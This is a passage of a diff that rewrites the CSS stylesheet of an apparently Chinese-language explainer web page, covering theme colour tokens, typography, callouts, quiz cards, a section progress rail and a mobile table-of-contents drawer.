@@ -8,54 +8,72 @@
 <style>
 /* ============ 设计令牌 ============ */
 :root{
-  --bg:#fbfaf8; --bg-soft:#ffffff; --bg-sunk:#f2f0ec;
-  --fg:#1c1b19; --fg-soft:#57534e; --fg-dim:#8b857e;
-  --line:#e3e0da; --line-soft:#eeece7;
-  --accent:#2f5fd0; --accent-soft:#e8eefc;
-  --ok:#1c7c54; --ok-soft:#e3f3ec;
-  --warn:#a4661a; --warn-soft:#fbf0dd;
-  --key:#8a3ea8; --key-soft:#f5e9fa;
+  --bg:#fbfaf7; --bg-soft:#ffffff; --bg-elev:#ffffff; --bg-sunk:#f3f1ec;
+  --fg:#1b1a18; --fg-soft:#524e49; --fg-dim:#878179;
+  --line:#e4e0d8; --line-soft:#efece6;
+
+  --accent:#2b5cd9; --accent-soft:#eef3fe; --accent-line:#cddbfb;
+  --ok:#177950;     --ok-soft:#edf8f2;     --ok-line:#bfe5d1;
+  --warn:#9e5f14;   --warn-soft:#fdf5e8;   --warn-line:#f2d9b1;
+  --err:#b83b3b;    --err-soft:#fdf0f0;
+  --key:#7c389c;    --key-soft:#f7effb;    --key-line:#e2c8ef;
+
   /* 图示配色（浅底） */
-  --d1:#2f5fd0; --d1-fill:#dfe8fb;
-  --d2:#1c7c54; --d2-fill:#dcefe6;
-  --d3:#a4661a; --d3-fill:#f8ecd8;
-  --d4:#8a3ea8; --d4-fill:#f1e4f7;
-  --d5:#5b6470; --d5-fill:#e7e9ec;
-  --shadow:0 1px 2px rgba(20,18,15,.05), 0 8px 24px rgba(20,18,15,.05);
+  --d1:#2b5cd9; --d1-fill:#e4ecfc;
+  --d2:#177950; --d2-fill:#dff2e8;
+  --d3:#9e5f14; --d3-fill:#faeedb;
+  --d4:#7c389c; --d4-fill:#f2e5f8;
+  --d5:#5c6572; --d5-fill:#e9ebee;
+
+  --shadow-sm:0 1px 2px rgba(20,18,15,.04);
+  --shadow:0 1px 3px rgba(20,18,15,.05), 0 10px 28px -6px rgba(20,18,15,.06);
+  --shadow-pop:0 12px 36px rgba(20,18,15,.14), 0 2px 6px rgba(20,18,15,.06);
   --radius:14px;
   --maxw:820px;
 }
 @media (prefers-color-scheme: dark){
   :root:not([data-theme="light"]){
-    --bg:#14151a; --bg-soft:#1b1d23; --bg-sunk:#101115;
-    --fg:#e9e7e3; --fg-soft:#b3b0aa; --fg-dim:#807d77;
-    --line:#2c2f37; --line-soft:#23262c;
-    --accent:#88aaff; --accent-soft:#1d2436;
-    --ok:#6fcfa0; --ok-soft:#152a22;
-    --warn:#e0a962; --warn-soft:#2d2417;
-    --key:#cd9bea; --key-soft:#26192d;
-    --d1:#88aaff; --d1-fill:#1e2740;
-    --d2:#6fcfa0; --d2-fill:#162a23;
-    --d3:#e0a962; --d3-fill:#2c2418;
-    --d4:#cd9bea; --d4-fill:#271a2e;
-    --d5:#98a0ac; --d5-fill:#222630;
-    --shadow:0 1px 2px rgba(0,0,0,.35), 0 8px 24px rgba(0,0,0,.30);
+    --bg:#131419; --bg-soft:#1a1c23; --bg-elev:#21242d; --bg-sunk:#0e0f13;
+    --fg:#eceae5; --fg-soft:#b6b2ab; --fg-dim:#807c75;
+    --line:#2b2e38; --line-soft:#21242c;
+
+    --accent:#8ab0ff; --accent-soft:#1a2338; --accent-line:#2c3e66;
+    --ok:#6ad29e;     --ok-soft:#142820;     --ok-line:#23493a;
+    --warn:#e5ae63;   --warn-soft:#292116;   --warn-line:#4d3b22;
+    --err:#f08585;    --err-soft:#2c191b;
+    --key:#d19ef0;    --key-soft:#24192c;    --key-line:#442c54;
+
+    --d1:#8ab0ff; --d1-fill:#1d2740;
+    --d2:#6ad29e; --d2-fill:#162a22;
+    --d3:#e5ae63; --d3-fill:#2c2317;
+    --d4:#d19ef0; --d4-fill:#261a2e;
+    --d5:#969fab; --d5-fill:#222630;
+
+    --shadow-sm:0 1px 2px rgba(0,0,0,.30);
+    --shadow:0 1px 3px rgba(0,0,0,.35), 0 10px 28px -6px rgba(0,0,0,.35);
+    --shadow-pop:0 16px 42px rgba(0,0,0,.55), 0 2px 8px rgba(0,0,0,.35);
   }
 }
 :root[data-theme="dark"]{
-  --bg:#14151a; --bg-soft:#1b1d23; --bg-sunk:#101115;
-  --fg:#e9e7e3; --fg-soft:#b3b0aa; --fg-dim:#807d77;
-  --line:#2c2f37; --line-soft:#23262c;
-  --accent:#88aaff; --accent-soft:#1d2436;
-  --ok:#6fcfa0; --ok-soft:#152a22;
-  --warn:#e0a962; --warn-soft:#2d2417;
-  --key:#cd9bea; --key-soft:#26192d;
-  --d1:#88aaff; --d1-fill:#1e2740;
-  --d2:#6fcfa0; --d2-fill:#162a23;
-  --d3:#e0a962; --d3-fill:#2c2418;
-  --d4:#cd9bea; --d4-fill:#271a2e;
-  --d5:#98a0ac; --d5-fill:#222630;
-  --shadow:0 1px 2px rgba(0,0,0,.35), 0 8px 24px rgba(0,0,0,.30);
+  --bg:#131419; --bg-soft:#1a1c23; --bg-elev:#21242d; --bg-sunk:#0e0f13;
+  --fg:#eceae5; --fg-soft:#b6b2ab; --fg-dim:#807c75;
+  --line:#2b2e38; --line-soft:#21242c;
+
+  --accent:#8ab0ff; --accent-soft:#1a2338; --accent-line:#2c3e66;
+  --ok:#6ad29e;     --ok-soft:#142820;     --ok-line:#23493a;
+  --warn:#e5ae63;   --warn-soft:#292116;   --warn-line:#4d3b22;
+  --err:#f08585;    --err-soft:#2c191b;
+  --key:#d19ef0;    --key-soft:#24192c;    --key-line:#442c54;
+
+  --d1:#8ab0ff; --d1-fill:#1d2740;
+  --d2:#6ad29e; --d2-fill:#162a22;
+  --d3:#e5ae63; --d3-fill:#2c2317;
+  --d4:#d19ef0; --d4-fill:#261a2e;
+  --d5:#969fab; --d5-fill:#222630;
+
+  --shadow-sm:0 1px 2px rgba(0,0,0,.30);
+  --shadow:0 1px 3px rgba(0,0,0,.35), 0 10px 28px -6px rgba(0,0,0,.35);
+  --shadow-pop:0 16px 42px rgba(0,0,0,.55), 0 2px 8px rgba(0,0,0,.35);
 }
 
 /* ============ 基础排版 ============ */
@@ -67,155 +85,427 @@ body{
   font-family:-apple-system,BlinkMacSystemFont,"Segoe UI","PingFang SC","Hiragino Sans GB","Microsoft YaHei","Noto Sans CJK SC",sans-serif;
   font-size:17px; line-height:1.85;
   text-rendering:optimizeLegibility;
+  -webkit-font-smoothing:antialiased;
+  text-autospace:normal;
 }
-p{margin:0 0 1em}
-a{color:var(--accent); text-underline-offset:3px}
-code,kbd{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;font-size:.88em}
-:not(pre)>code{background:var(--bg-sunk);border:1px solid var(--line-soft);border-radius:5px;padding:.1em .38em}
-pre{background:var(--bg-sunk);border:1px solid var(--line);border-radius:10px;padding:14px 16px;overflow-x:auto;line-height:1.6}
-hr{border:0;border-top:1px solid var(--line);margin:2.5em 0}
+p{margin:0 0 1.05em}
+a{color:var(--accent); text-underline-offset:3px; text-decoration-thickness:1px}
+a:hover{text-decoration-thickness:2px}
+.muted{color:var(--fg-dim); font-size:.86em}
+code,kbd{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace; font-size:.86em}
+:not(pre)>code{
+  background:var(--bg-sunk); border:1px solid var(--line);
+  border-radius:5px; padding:.12em .42em; color:var(--fg);
+}
+pre{
+  background:var(--bg-sunk); border:1px solid var(--line); border-radius:11px;
+  padding:14px 16px; overflow-x:auto; line-height:1.62; font-size:14.5px; margin:18px 0;
+}
+hr{border:0; border-top:1px solid var(--line); margin:2.5em 0}
 
-/* ============ 骨架 ============ */
-.wrap{max-width:var(--maxw); margin:0 auto; padding:0 20px 80px}
-header.top{padding:52px 0 22px; border-bottom:1px solid var(--line)}
+/* ============ 窄屏顶部阅读进度细条 ============ */
+.top-progress{
+  position:fixed; top:0; left:0; right:0; height:2.5px; z-index:40;
+  background:transparent; pointer-events:none;
+}
+.top-progress-bar{height:100%; width:0; background:var(--accent); transition:width .08s linear}
+@media (min-width:1300px){ .top-progress{display:none} }
+
+/* ============ 骨架（正文严格视口居中：左右外边距必须同为 auto） ============ */
+.wrap{max-width:var(--maxw); margin:0 auto; padding:0 22px 96px}
+header.top{padding:44px 0 28px; border-bottom:1px solid var(--line)}
 main{min-width:0}
 
-.kicker{display:flex;flex-wrap:wrap;align-items:center;gap:8px;font-size:13px;color:var(--fg-dim);margin-bottom:14px}
-.kicker .tag{background:var(--bg-sunk);border:1px solid var(--line);border-radius:999px;padding:2px 10px}
-h1{font-size:clamp(28px,4.4vw,40px); line-height:1.3; margin:0 0 14px; letter-spacing:-.01em}
-.oneliner{font-size:19px;line-height:1.7;color:var(--fg-soft);margin:0;max-width:64ch}
+.topbar{
+  display:flex; align-items:center; justify-content:space-between; gap:12px;
+  margin-bottom:18px;
+}
+.kicker{display:flex; flex-wrap:wrap; align-items:center; gap:7px; font-size:13px; color:var(--fg-dim)}
+.kicker .crumb-link{
+  display:inline-flex; align-items:center; gap:4px;
+  background:var(--bg-soft); border:1px solid var(--line); border-radius:999px;
+  padding:2.5px 11px; color:var(--fg-soft); text-decoration:none; font-weight:500;
+  box-shadow:var(--shadow-sm); transition:border-color .15s, color .15s;
+}
+.kicker .crumb-link:hover{border-color:var(--accent); color:var(--accent)}
+.kicker .tag{
+  background:var(--bg-sunk); border:1px solid var(--line-soft);
+  border-radius:999px; padding:2px 10px; color:var(--fg-soft);
+}
+.kicker .sep{opacity:.45}
+.kicker time{font-variant-numeric:tabular-nums}
 
-/* ============ 章节导航 · 可拖动的阅读进度轨道 ============ */
-.rail{position:fixed; top:0; right:0; height:100vh; width:34px; z-index:20;
-      display:flex; align-items:center; pointer-events:none}
-.rail-inner{position:relative; width:100%; height:min(74vh,640px)}
-.rail-track{position:absolute; right:0; top:0; width:2px; height:100%;
-            background:var(--line); border-radius:2px; pointer-events:auto; cursor:pointer}
-.rail-track::before{content:""; position:absolute; right:-13px; top:-8px; width:28px; height:calc(100% + 16px)}
-.rail-fill{position:absolute; right:0; top:0; width:2px; height:0;
-           background:var(--accent); border-radius:2px}
-.rail-thumb{position:absolute; right:-4px; top:0; width:10px; height:10px; border-radius:50%;
-            background:var(--accent); box-shadow:0 0 0 3px var(--bg); transform:translateY(-50%);
-            cursor:grab; pointer-events:auto; touch-action:none}
-.rail-thumb:active{cursor:grabbing}
-.rail-thumb:focus-visible{outline:2px solid var(--accent); outline-offset:4px}
-.rail.dragging .rail-thumb{transform:translateY(-50%) scale(1.35)}
+.theme-btn{
+  flex:none; display:inline-flex; align-items:center; gap:6px;
+  height:32px; padding:0 11px; border-radius:999px;
+  border:1px solid var(--line); background:var(--bg-soft); color:var(--fg-soft);
+  cursor:pointer; box-shadow:var(--shadow-sm); font-size:12.5px; font-family:inherit;
+  transition:border-color .15s, color .15s;
+}
+.theme-btn:hover{border-color:var(--fg-dim); color:var(--fg)}
+.theme-btn svg{width:14px; height:14px; stroke:currentColor; fill:none; stroke-width:1.8; stroke-linecap:round; stroke-linejoin:round}
 
-.rail-item{position:absolute; right:-3px; transform:translateY(-50%);
-           display:flex; flex-direction:row-reverse; align-items:center; gap:10px;
-           text-decoration:none; pointer-events:auto; white-space:nowrap}
-.rail-item .dot{width:8px; height:8px; border-radius:50%; flex:none;
-                background:var(--bg); box-shadow:inset 0 0 0 2px var(--line);
-                transition:box-shadow .15s, background .15s}
-.rail-item .lbl{font-size:12.5px; line-height:1.5; color:var(--fg-dim);
-                opacity:0; transform:translateX(8px); transition:opacity .18s, transform .18s, color .15s;
-                background:var(--bg-soft); border:1px solid var(--line); border-radius:7px;
-                padding:3px 9px; box-shadow:var(--shadow)}
-.rail-item:hover .dot{box-shadow:inset 0 0 0 2px var(--fg-dim)}
-.rail-item.done .dot{box-shadow:inset 0 0 0 2px var(--accent)}
-.rail-item.active .dot{background:var(--accent); box-shadow:inset 0 0 0 2px var(--accent)}
-.rail-item.active .lbl{color:var(--accent); font-weight:600}
-.rail-item:hover .lbl, .rail-item:focus-visible .lbl,
-.rail.dragging .rail-item.active .lbl{opacity:1; transform:none}
+h1{
+  font-size:clamp(28px,4.4vw,40px); line-height:1.28; margin:0 0 14px;
+  letter-spacing:-.015em; text-wrap:balance;
+}
+.oneliner{font-size:19px; line-height:1.68; color:var(--fg-soft); margin:0; max-width:64ch}
 
-@media (min-width:1300px){
-  .rail{right:auto; left:calc(50% + var(--maxw)/2 + 32px); width:200px}
-  .rail-track{right:auto; left:0}
-  .rail-track::before{right:auto; left:-13px}
-  .rail-fill{right:auto; left:0}
-  .rail-thumb{right:auto; left:-4px}
-  .rail-item{right:auto; left:-3px; flex-direction:row}
-  .rail-item .lbl{opacity:1; transform:none; background:none; border:0; box-shadow:none; padding:0}
-  .rail-item:hover .lbl{color:var(--fg)}
+/* ============ 分节与标题层级 ============ */
+section{padding-top:42px; scroll-margin-top:24px}
+section + section{margin-top:42px; border-top:1px solid var(--line-soft)}
+
+.sec-head{
+  display:flex; flex-wrap:wrap; align-items:baseline; justify-content:space-between;
+  gap:8px 16px; margin-bottom:8px;
+}
+section > h2, .sec-head > h2{
+  font-size:24px; line-height:1.38; margin:0 0 8px; letter-spacing:-.01em;
+  display:flex; align-items:center; gap:11px; text-wrap:balance;
+}
+.sec-head > h2{margin-bottom:0}
+section h2 .num{
+  flex:none; font-size:12.5px; font-variant-numeric:tabular-nums; color:var(--accent);
+  background:var(--accent-soft); border:1px solid var(--accent-line);
+  border-radius:7px; padding:1.5px 8px; font-weight:700; letter-spacing:.02em;
+}
+.sec-lead{margin:0 0 20px; color:var(--fg-dim); font-size:14.5px; line-height:1.65}
+
+h3{
+  font-size:19px; line-height:1.45; margin:1.9em 0 .65em; font-weight:650;
+  display:flex; align-items:center; gap:9px; color:var(--fg);
+}
+h3::before{
+  content:""; flex:none; width:3.5px; height:16px; border-radius:2px;
+  background:var(--accent); opacity:.85;
 }
 
-/* ============ 分节 ============ */
-section{padding-top:44px; scroll-margin-top:24px}
-section > h2{
-  font-size:24px; line-height:1.4; margin:0 0 6px; letter-spacing:-.005em;
-  display:flex; align-items:baseline; gap:12px;
-}
-section > h2 .num{
-  flex:none; font-size:13px; font-variant-numeric:tabular-nums; color:var(--accent);
-  background:var(--accent-soft); border-radius:8px; padding:2px 9px; font-weight:600;
-}
-.sec-goal{margin:0 0 18px; color:var(--fg-dim); font-size:14.5px}
-h3{font-size:18px;margin:1.8em 0 .5em}
-ul,ol{padding-left:1.35em;margin:0 0 1em}
-li{margin:.3em 0}
+ul,ol{padding-left:1.35em; margin:0 0 1.1em}
+li{margin:.42em 0}
 li::marker{color:var(--fg-dim)}
 
-/* ============ 卡片 / 提示块 ============ */
-.card{background:var(--bg-soft);border:1px solid var(--line);border-radius:var(--radius);
-      padding:20px 22px;box-shadow:var(--shadow);margin:18px 0}
+/* 高密度编号拆解列表（长条目使用） */
+ol.step-list{
+  list-style:none; padding:0; margin:16px 0 22px;
+  display:grid; gap:12px; counter-reset:step;
+}
+ol.step-list > li{
+  counter-increment:step; margin:0;
+  background:var(--bg-soft); border:1px solid var(--line); border-radius:12px;
+  padding:15px 18px 15px 52px; position:relative; box-shadow:var(--shadow-sm);
+  font-size:16px; line-height:1.8;
+}
+ol.step-list > li::before{
+  content:counter(step, decimal-leading-zero);
+  position:absolute; left:16px; top:16px;
+  width:25px; height:25px; border-radius:7px;
+  background:var(--accent-soft); border:1px solid var(--accent-line);
+  color:var(--accent); font-size:12px; font-weight:700;
+  font-variant-numeric:tabular-nums; display:grid; place-items:center;
+}
+
+/* ============ 卡片 / 提示块 / 误区对照卡 ============ */
+.card{
+  background:var(--bg-soft); border:1px solid var(--line); border-radius:var(--radius);
+  padding:20px 24px; box-shadow:var(--shadow); margin:20px 0;
+}
 .card > :last-child{margin-bottom:0}
-.callout{border-radius:var(--radius);padding:16px 20px;margin:18px 0;border:1px solid;font-size:16px}
+
+.callout{
+  position:relative; border-radius:12px; padding:16px 20px 16px 22px; margin:20px 0;
+  border:1px solid var(--line); border-left-width:4px; font-size:16px; line-height:1.8;
+}
 .callout > :last-child{margin-bottom:0}
-.callout .lbl{display:block;font-size:12px;letter-spacing:.1em;font-weight:700;margin-bottom:6px;opacity:.95}
-.callout.tldr{background:var(--accent-soft);border-color:transparent;color:var(--fg)}
+.callout .lbl{
+  display:inline-flex; align-items:center; gap:6px;
+  font-size:12px; letter-spacing:.08em; font-weight:700; margin-bottom:7px;
+  text-transform:uppercase;
+}
+.callout .lbl svg{width:14px; height:14px; stroke:currentColor; fill:none; stroke-width:2; stroke-linecap:round; stroke-linejoin:round}
+.callout.tldr{background:var(--accent-soft); border-color:var(--accent-line); border-left-color:var(--accent)}
 .callout.tldr .lbl{color:var(--accent)}
-.callout.key {background:var(--key-soft); border-color:transparent}
+.callout.key {background:var(--key-soft);    border-color:var(--key-line);    border-left-color:var(--key)}
 .callout.key .lbl{color:var(--key)}
-.callout.warn{background:var(--warn-soft);border-color:transparent}
+.callout.warn{background:var(--warn-soft);   border-color:var(--warn-line);   border-left-color:var(--warn)}
 .callout.warn .lbl{color:var(--warn)}
-.callout.ok  {background:var(--ok-soft);  border-color:transparent}
+.callout.ok  {background:var(--ok-soft);     border-color:var(--ok-line);     border-left-color:var(--ok)}
 .callout.ok .lbl{color:var(--ok)}
 
-/* ============ 图示 ============ */
-figure{margin:24px 0;padding:0}
-figure svg{display:block;width:100%;height:auto;
-  background:var(--bg-soft);border:1px solid var(--line);border-radius:var(--radius)}
-figure svg text{font-family:inherit}
-figcaption{margin-top:10px;font-size:14px;color:var(--fg-dim);line-height:1.65;text-align:center}
-figcaption b{color:var(--fg-soft)}
-figure .fig-note{margin-top:6px;font-size:13px;color:var(--fg-dim);text-align:center}
-figure.narrow svg{max-width:min(100%,380px);margin-inline:auto}
+.callout .limit-split{
+  margin-top:12px; padding-top:12px; border-top:1px dashed var(--key-line);
+  font-size:15.5px; color:var(--fg-soft);
+}
+.callout .limit-split b.tag-limit{
+  display:inline-block; font-size:12px; padding:1px 7px; border-radius:5px;
+  background:var(--warn-soft); border:1px solid var(--warn-line); color:var(--warn);
+  margin-right:6px; vertical-align:1px;
+}
 
-/* ============ 表格 ============ */
-.table-scroll{overflow-x:auto;margin:18px 0;border:1px solid var(--line);border-radius:var(--radius)}
-table{border-collapse:collapse;width:100%;font-size:15.5px;min-width:460px}
-th,td{padding:11px 14px;text-align:left;border-bottom:1px solid var(--line-soft);vertical-align:top}
-thead th{background:var(--bg-sunk);font-size:13.5px;letter-spacing:.02em;color:var(--fg-soft);white-space:nowrap}
+/* “误区 vs 实际”轻量对照卡片组 */
+.myth-list{display:grid; gap:12px; margin:18px 0 24px}
+.myth-card{
+  background:var(--bg-soft); border:1px solid var(--line); border-radius:12px;
+  padding:15px 18px; box-shadow:var(--shadow-sm);
+}
+.myth-row{display:flex; align-items:flex-start; gap:10px; font-size:15.5px; line-height:1.75}
+.myth-row + .myth-row{margin-top:10px; padding-top:10px; border-top:1px dashed var(--line)}
+.myth-badge{
+  flex:none; font-size:11.5px; font-weight:700; border-radius:5px;
+  padding:1.5px 7px; margin-top:3px; letter-spacing:.03em;
+}
+.myth-badge.bad{background:var(--err-soft); color:var(--err); border:1px solid rgba(184,59,59,.22)}
+.myth-badge.good{background:var(--ok-soft); color:var(--ok); border:1px solid var(--ok-line)}
+.myth-row.is-myth .myth-txt{color:var(--fg); font-weight:600}
+.myth-row.is-fact .myth-txt{color:var(--fg-soft)}
+
+/* ============ 图示 ============ */
+figure{margin:26px 0; padding:0}
+figure svg{
+  display:block; width:100%; height:auto;
+  background:var(--bg-soft); border:1px solid var(--line); border-radius:var(--radius);
+  padding:16px 18px; box-shadow:var(--shadow-sm);
+}
+figure svg text{font-family:inherit}
+figure.narrow svg{max-width:min(100%,400px); margin-inline:auto}
+figcaption{
+  margin-top:10px; font-size:13.5px; color:var(--fg-dim); line-height:1.65; text-align:center;
+}
+figcaption b{color:var(--fg-soft)}
+figcaption .fig-num{
+  display:inline-block; font-size:12px; font-weight:600; color:var(--fg-soft);
+  background:var(--bg-sunk); border:1px solid var(--line); border-radius:999px;
+  padding:0 8px; margin-right:6px;
+}
+figure .fig-note{margin-top:6px; font-size:13px; color:var(--fg-dim); text-align:center}
+
+/* ============ 代码块 + 一键复制顶栏 ============ */
+.code-box{
+  margin:18px 0; border:1px solid var(--line); border-radius:11px;
+  overflow:hidden; background:var(--bg-sunk);
+}
+.code-bar{
+  display:flex; align-items:center; justify-content:space-between;
+  padding:6px 12px 6px 15px; background:var(--bg-soft); border-bottom:1px solid var(--line-soft);
+  font-size:12px; color:var(--fg-dim);
+}
+.code-lang{font-family:ui-monospace,SFMono-Regular,Menlo,monospace; font-weight:600}
+.copy-btn{
+  appearance:none; border:1px solid var(--line); background:var(--bg-sunk);
+  color:var(--fg-soft); border-radius:6px; padding:2px 9px; font-size:12px;
+  font-family:inherit; cursor:pointer; transition:border-color .15s, color .15s;
+}
+.copy-btn:hover{border-color:var(--accent); color:var(--accent)}
+.copy-btn.copied{border-color:var(--ok); color:var(--ok); background:var(--ok-soft)}
+.code-box pre{margin:0; border:0; border-radius:0; padding:14px 16px}
+
+/* ============ 表格（含窄屏横向滚动边缘阴影提示） ============ */
+.table-scroll{
+  overflow-x:auto; margin:20px 0; border:1px solid var(--line); border-radius:var(--radius);
+  box-shadow:var(--shadow-sm);
+  background:
+    linear-gradient(to right, var(--bg-soft) 24%, rgba(255,255,255,0)),
+    linear-gradient(to left,  var(--bg-soft) 24%, rgba(255,255,255,0)) 100% 0,
+    radial-gradient(farthest-side at 0 50%, rgba(0,0,0,.10), rgba(0,0,0,0)),
+    radial-gradient(farthest-side at 100% 50%, rgba(0,0,0,.10), rgba(0,0,0,0)) 100% 0;
+  background-repeat:no-repeat;
+  background-color:var(--bg-soft);
+  background-size:36px 100%, 36px 100%, 12px 100%, 12px 100%;
+  background-attachment:local, local, scroll, scroll;
+}
+table{border-collapse:collapse; width:100%; font-size:15.5px; min-width:480px}
+th,td{padding:12px 15px; text-align:left; border-bottom:1px solid var(--line-soft); vertical-align:top}
+thead th{
+  background:var(--bg-sunk); font-size:13px; font-weight:650; letter-spacing:.02em;
+  color:var(--fg-soft); white-space:nowrap; border-bottom:1px solid var(--line);
+}
 tbody tr:last-child td{border-bottom:0}
+tbody tr:hover td{background:rgba(127,127,127,.035)}
 
 /* ============ 自测 ============ */
-.quiz{border:1px solid var(--line);border-radius:12px;background:var(--bg-soft);margin:12px 0;overflow:hidden}
-.quiz summary{cursor:pointer;padding:13px 18px;font-weight:600;list-style:none;display:flex;gap:10px;align-items:flex-start}
+.quiz-toggle-all{
+  appearance:none; border:1px solid var(--line); background:var(--bg-soft);
+  color:var(--fg-soft); border-radius:999px; padding:3px 11px; font-size:12.5px;
+  font-family:inherit; cursor:pointer; transition:border-color .15s, color .15s;
+}
+.quiz-toggle-all:hover{border-color:var(--accent); color:var(--accent)}
+
+.quiz{
+  border:1px solid var(--line); border-radius:12px; background:var(--bg-soft);
+  margin:12px 0; overflow:hidden; box-shadow:var(--shadow-sm);
+  transition:border-color .15s;
+}
+.quiz:hover{border-color:var(--fg-dim)}
+.quiz[open]{border-color:var(--accent-line)}
+.quiz summary{
+  cursor:pointer; padding:14px 18px; font-weight:600; list-style:none;
+  display:flex; gap:11px; align-items:flex-start; line-height:1.65;
+}
 .quiz summary::-webkit-details-marker{display:none}
-.quiz summary::before{content:"?";flex:none;width:22px;height:22px;border-radius:6px;background:var(--accent-soft);
-  color:var(--accent);font-size:13px;display:grid;place-items:center;margin-top:3px}
+.quiz summary::before{
+  content:"?"; flex:none; width:23px; height:23px; border-radius:7px;
+  background:var(--accent-soft); border:1px solid var(--accent-line);
+  color:var(--accent); font-size:13px; font-weight:700;
+  display:grid; place-items:center; margin-top:2px;
+}
+.quiz summary::after{
+  content:""; flex:none; width:8px; height:8px; margin-left:auto; margin-top:9px;
+  border-right:1.8px solid var(--fg-dim); border-bottom:1.8px solid var(--fg-dim);
+  transform:rotate(45deg); transition:transform .2s ease, border-color .15s;
+}
 .quiz[open] summary{border-bottom:1px solid var(--line-soft)}
-.quiz .ans{padding:14px 18px 4px;color:var(--fg-soft)}
+.quiz[open] summary::after{transform:rotate(-135deg); margin-top:12px; border-color:var(--accent)}
+.quiz .ans{padding:15px 20px 5px 52px; color:var(--fg-soft); background:var(--bg); font-size:16px}
+@media (max-width:600px){ .quiz .ans{padding-left:18px} }
 .quiz .ans > :last-child{margin-bottom:1em}
 
 /* ============ 页脚 ============ */
-footer{margin-top:64px;padding-top:22px;border-top:1px solid var(--line);
-  font-size:14px;color:var(--fg-dim);display:flex;flex-wrap:wrap;gap:6px 18px;justify-content:space-between}
-footer a{color:var(--fg-soft)}
+footer{
+  margin-top:68px; padding-top:24px; border-top:1px solid var(--line);
+  font-size:13.5px; color:var(--fg-dim);
+  display:flex; flex-wrap:wrap; gap:8px 18px; justify-content:space-between; align-items:center;
+}
+footer a{color:var(--fg-soft); text-decoration:none}
+footer a:hover{color:var(--accent); text-decoration:underline}
+.footer-nav{display:flex; gap:14px; font-weight:500}
 
-.theme-btn{position:fixed;left:16px;bottom:16px;z-index:21;width:40px;height:40px;border-radius:50%;
-  border:1px solid var(--line);background:var(--bg-soft);color:var(--fg-soft);cursor:pointer;
-  box-shadow:var(--shadow);font-size:16px;line-height:1}
-.theme-btn:hover{color:var(--fg)}
+/* ============ 宽屏章节进度轨（≥1300px 常驻，自动编号 + 防重叠） ============ */
+.rail{display:none}
+@media (min-width:1300px){
+  .rail{
+    position:fixed; top:0; left:calc(50% + var(--maxw)/2 + 36px); width:208px; height:100vh;
+    z-index:20; display:flex; align-items:center; pointer-events:none;
+  }
+  .rail-inner{position:relative; width:100%; height:min(74vh, 620px); counter-reset:rail}
+  .rail-track{
+    position:absolute; left:0; top:0; width:2px; height:100%;
+    background:var(--line); border-radius:2px; pointer-events:auto; cursor:pointer;
+  }
+  .rail-track::before{
+    content:""; position:absolute; left:-10px; top:-8px; width:22px; height:calc(100% + 16px);
+  }
+  .rail-fill{
+    position:absolute; left:0; top:0; width:2px; height:0;
+    background:var(--accent); border-radius:2px;
+  }
+  .rail-thumb{
+    position:absolute; left:-4px; top:0; width:10px; height:10px; border-radius:50%;
+    background:var(--accent); box-shadow:0 0 0 3px var(--bg); transform:translateY(-50%);
+    cursor:grab; pointer-events:auto; touch-action:none; z-index:2;
+    transition:transform .12s ease;
+  }
+  .rail-thumb:active{cursor:grabbing}
+  .rail-thumb:focus-visible{outline:2px solid var(--accent); outline-offset:4px}
+  .rail.dragging .rail-thumb{transform:translateY(-50%) scale(1.35)}
+
+  .rail-item{
+    position:absolute; left:-3px; transform:translateY(-50%);
+    display:flex; align-items:center; gap:11px;
+    text-decoration:none; pointer-events:auto; white-space:nowrap; padding:2px 0;
+  }
+  .rail-item .dot{
+    width:8px; height:8px; border-radius:50%; flex:none;
+    background:var(--bg); box-shadow:inset 0 0 0 2px var(--line);
+    transition:box-shadow .15s, background .15s;
+  }
+  .rail-item .lbl{
+    font-size:12.5px; line-height:1.4; color:var(--fg-dim);
+    transition:color .15s, transform .15s;
+  }
+  .rail-item .lbl::before{
+    counter-increment:rail; content:counter(rail, decimal-leading-zero);
+    font-variant-numeric:tabular-nums; font-size:11px; opacity:.65; margin-right:5px;
+  }
+  .rail-item:hover .dot{box-shadow:inset 0 0 0 2px var(--fg-soft)}
+  .rail-item:hover .lbl{color:var(--fg); transform:translateX(2px)}
+  .rail-item.done .dot{box-shadow:inset 0 0 0 2px var(--accent)}
+  .rail-item.active .dot{background:var(--accent); box-shadow:inset 0 0 0 2px var(--accent)}
+  .rail-item.active .lbl{color:var(--accent); font-weight:600}
+}
+
+/* ============ 窄屏/移动端：右下角章节胶囊 + 底部目录抽屉 ============ */
+.toc-fab{
+  position:fixed; right:16px; bottom:18px; z-index:30;
+  display:inline-flex; align-items:center; gap:8px;
+  height:40px; padding:0 15px; border-radius:999px;
+  border:1px solid var(--line); background:var(--bg-elev); color:var(--fg);
+  box-shadow:var(--shadow-pop); cursor:pointer; font-family:inherit; font-size:13px; font-weight:500;
+  max-width:calc(100vw - 32px);
+}
+.toc-fab .fab-pct{
+  font-variant-numeric:tabular-nums; font-size:11.5px; font-weight:700;
+  color:var(--accent); background:var(--accent-soft); padding:1px 7px; border-radius:999px;
+}
+.toc-fab .fab-cur{
+  overflow:hidden; text-overflow:ellipsis; white-space:nowrap; max-width:165px; color:var(--fg-soft);
+}
+.toc-sheet-mask{
+  position:fixed; inset:0; z-index:45; background:rgba(0,0,0,.38);
+  opacity:0; pointer-events:none; transition:opacity .2s ease;
+}
+.toc-sheet{
+  position:fixed; left:0; right:0; bottom:0; z-index:46;
+  max-width:520px; margin:0 auto;
+  background:var(--bg-elev); border-top:1px solid var(--line);
+  border-radius:18px 18px 0 0; box-shadow:var(--shadow-pop);
+  padding:14px 18px 24px;
+  transform:translateY(104%); transition:transform .24s cubic-bezier(.22,1,.36,1);
+  max-height:76vh; overflow-y:auto;
+}
+body.sheet-open .toc-sheet-mask{opacity:1; pointer-events:auto}
+body.sheet-open .toc-sheet{transform:translateY(0)}
+.toc-sheet-head{
+  display:flex; align-items:center; justify-content:space-between;
+  padding-bottom:10px; margin-bottom:8px; border-bottom:1px solid var(--line-soft);
+  font-size:13.5px; font-weight:600; color:var(--fg-soft);
+}
+.toc-sheet-close{
+  border:0; background:var(--bg-sunk); color:var(--fg-soft);
+  width:28px; height:28px; border-radius:50%; cursor:pointer; font-size:15px;
+}
+.toc-sheet-list{list-style:none; margin:0; padding:0; display:grid; gap:4px}
+.toc-sheet-list a{
+  display:flex; align-items:center; gap:10px; padding:9px 12px; border-radius:9px;
